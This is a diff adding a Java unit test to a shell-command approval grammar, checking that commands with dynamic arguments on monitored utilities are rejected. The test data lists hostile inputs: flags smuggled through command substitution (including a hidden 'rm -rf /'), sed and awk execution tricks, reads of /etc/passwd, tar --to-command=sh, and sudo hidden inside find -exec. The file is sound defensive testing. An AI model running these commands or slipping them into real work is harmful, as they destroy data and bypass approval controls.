@@ -1094,4 +1094,90 @@ class PosixCommandLineGrammarTest {
             "rsync -n RSYNC://attacker.example/mod /tmp/dst"
         ));
     }
+
+    @Test
+    @DisplayName("Dynamic arguments on all monitored utilities fail closed, find -exec dynamic head marks sudo, and sed -l option order preserves expression scanning")
+    void dynamicArgumentsOnMonitoredUtilitiesAndSedShortFlagOrderingFailClosed() {
+        RuleApprovalPolicy policy = new RuleApprovalPolicy();
+        CommandNames approved = new CommandNames(List.of(
+            "echo", "find", "sed", "awk", "gawk", "mawk", "nawk", "tar", "git", "curl", "wget", "sort", "uniq", "rsync"
+        ).stream().map(name -> (io.github.jaeseongs95.opermand.domain.command.PolicyName) new LinuxPolicyName(name)).toList());
+        TargetRule rule = new TargetRule(
+            new TargetId("prod"), TargetConnection.of("a".repeat(64)), new ProfileAlias("writer"), TargetOs.LINUX,
+            approved, new CommandNames(List.of()), Toggle.OFF, Toggle.OFF, Toggle.OFF, Toggle.OFF, SourceContract.NONE
+        );
+        RuleLookup lookup = new RuleLookup.Rule(rule);
+
+        List<String> dynamicUtilityCommands = List.of(
+            "find . $(echo -delete)",
+            "find . $(echo -exec) $(echo rm) -rf / \\;",
+            "find . $FLAG",
+            "find . `echo -delete`",
+            "find . *",
+            "sed -e $(echo '1e id') /etc/passwd",
+            "sed $SCRIPT /etc/passwd",
+            "sed `echo -i` /etc/passwd",
+            "sed 's/a/b/' *",
+            "awk $PROG /etc/passwd",
+            "gawk $(echo '{ system(\"id\") }') /etc/passwd",
+            "mawk `echo '{ print }'` /etc/passwd",
+            "nawk '{ print }' *",
+            "tar -t $(echo --to-command=sh) -f archive.tar",
+            "tar -t $(echo -x) -f archive.tar",
+            "tar -tf $ARCHIVE",
+            "tar -tf *",
+            "git log $(echo --output=/tmp/out)",
+            "git diff $TARGET",
+            "git status `echo --help`",
+            "git diff *",
+            "curl -H $(echo @/etc/hosts) https://example.com",
+            "curl -H $HDR https://example.com",
+            "curl `echo -o` /tmp/out https://example.com",
+            "curl https://example.com/*",
+            "wget --spider --header=$(echo x) https://example.com",
+            "wget --spider $URL",
+            "wget --spider `echo -O` /tmp/out https://example.com",
+            "wget --spider https://example.com/*",
+            "sort $(echo -o) /tmp/out /etc/passwd",
+            "sort $OPT /etc/passwd",
+            "sort `echo -o` /tmp/out /etc/passwd",
+            "sort *",
+            "uniq *",
+            "uniq $FILES",
+            "uniq $(echo /tmp/in) /tmp/out",
+            "uniq `echo /tmp/in`",
+            "rsync --dry-run $(echo --no-dry-run) /src /dst",
+            "rsync -n $FLAGS /src /dst",
+            "rsync -n `echo --delete` /src /dst",
+            "rsync -n /src/* /dst"
+        );
+        for (String line : dynamicUtilityCommands) {
+            CommandText text = new CommandText(line);
+            CommandLineAnalysis analysis = grammar.analyze(text);
+            assertThat(analysis.isComplete()).as(line).isFalse();
+            assertThat(rule.approves(analysis)).as(line).isFalse();
+            DecisionReason reason = policy.decideCommand(lookup, new ApprovalSubject.ShellCommand(text, analysis), false, false);
+            assertThat(reason).as(line).isEqualTo(DecisionReason.NO_MATCHING_RULE);
+        }
+
+        for (String dynamicExecSudo : List.of(
+            "find . -exec $(echo sudo) id \\;",
+            "find . -exec $CMD id \\;",
+            "find . -exec sh -c $(echo 'sudo id') \\;"
+        )) {
+            CommandText text = new CommandText(dynamicExecSudo);
+            CommandLineAnalysis analysis = grammar.analyze(text);
+            assertThat(analysis.isComplete()).as(dynamicExecSudo).isFalse();
+            assertThat(analysis.usesSudo()).as(dynamicExecSudo).isTrue();
+            DecisionReason reason = policy.decideCommand(lookup, new ApprovalSubject.ShellCommand(text, analysis), false, false);
+            assertThat(reason).as(dynamicExecSudo).isEqualTo(DecisionReason.SUDO_NOT_ENABLED);
+        }
+
+        // sed -l consumes the remainder of the same short-flag token, so -l0e must not set hasExplicitExpression and skip positional script inspection.
+        CommandText sedLFlagOrdering = new CommandText("sed -l0e '1e id' /etc/passwd");
+        CommandLineAnalysis sedAnalysis = grammar.analyze(sedLFlagOrdering);
+        assertThat(sedAnalysis.isComplete()).isFalse();
+        assertThat(policy.decideCommand(lookup, new ApprovalSubject.ShellCommand(sedLFlagOrdering, sedAnalysis), false, false))
+            .isEqualTo(DecisionReason.NO_MATCHING_RULE);
+    }
 }
